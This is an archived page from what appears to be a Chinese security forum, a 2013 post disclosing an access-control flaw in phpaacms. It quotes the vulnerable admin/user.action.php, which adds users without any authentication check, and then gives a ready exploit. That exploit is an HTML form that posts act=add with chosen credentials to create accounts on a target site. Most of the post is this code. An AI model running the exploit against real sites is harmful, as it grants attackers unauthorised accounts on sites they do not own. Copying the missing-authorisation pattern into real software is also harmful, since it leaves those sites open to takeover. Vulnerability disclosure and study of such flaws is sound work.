@@ -1,0 +1,178 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>phpaacms(不是phpcms)越权添加管理员</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>phpaacms(不是phpcms)越权添加管理员</h1>
+
+<div class="meta">
+
+作者：blackday
+
+<br>
+
+发布时间：2013-11-10 20:03:39
+
+<br>
+
+浏览：9405
+
+&nbsp;&nbsp;
+
+评论：44
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">phpaacms(不是phpcms)越权添加管理员</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-11-10 20:03:39</span>
+<span class="meta_comments"><a href="articles-24812.html#comments">44</a></span>
+                        <span class="meta_author"><a href="members-profile-6259.html" title="blackday" rel="author" class="article-meta-data"><i class="fa fa-user"></i>blackday</a></span>
+                        <span class="meta_eyes">9405</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+<font size="5"><br>
+这个cms是我在站长网下的，是我第一次挖到的漏洞，但也是目前第一个，可能是好高骛远，刚有个个小的就去挖有防御机制的了，之前在别的论坛发过，但论坛人多帖子多，不回复，看过的没过100人就沉了，这次期中考试花了我差不多一个月时间，一分钟网都没上过，有种要被封的危机感，无奈又发出来了<br>
+代码：<br>
+</font><div id="code0"><pre><code class="php">//admin/user.action.php<br>
+&lt;?php<br>
+header('Content-Type: text/html; charset=utf-8');<br>
+require_once ("global.php");<br>
+$act = $_POST ['act'];<br>
+<br>
+if ($act=='add') {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if(empty($_POST['username'])){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; exit("&lt;script&gt;alert('用户名不能为空!');window.history.go(-1)&lt;/script&gt;");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if(empty($_POST['password'])){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; exit("&lt;script&gt;alert('密码不能为空!');window.history.go(-1)&lt;/script&gt;");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if($_POST['password']!=$_POST['password2']){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; exit("&lt;script&gt;alert('两次密码输入不一致!');window.history.go(-1)&lt;/script&gt;");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if(check_username($_SESSION['username'])){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; exit("&lt;script&gt;alert('用户 ".$_POST['username']." 已经存在!');window.history.go(-1)&lt;/script&gt;");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $record = array(<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'username'&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; =&gt;$_POST ['username'],<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'password'&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; =&gt;md5($_POST ['password']),<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'userflag'&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; =&gt;$_POST ['userflag']<br>
+&nbsp; &nbsp; &nbsp; &nbsp; );<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $id = $db-&gt;save('phpaadb_users',$record);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; header("Location: user.php");<br>
+}<br>
+?&gt;</code></pre></div><font size="5">exp</font><div id="code1"><pre><code class="xhtml">&lt;html&gt;<br>
+&lt;body&gt;<br>
+<br>
+&lt;form action="/admin/user.action.php" method="post"&gt;<br>
+act: &lt;input type="text" name="act" value="add" /&gt;<br>
+username: &lt;input type="text" name="username" /&gt;<br>
+password: &lt;input type="text" name="password" /&gt;<br>
+password2: &lt;input type="text" name="password2" /&gt;<br>
+&lt;input type="submit" /&gt;<br>
+&lt;/form&gt;<br>
+<br>
+&lt;/body&gt;<br>
+&lt;/html&gt;</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1311/13111020065884c5d7feed72d6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1311/13111020065884c5d7feed72d6.png" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6259.html"><span>blackday</span></a><span class="posts">8篇文章</span><span class="posts">60篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
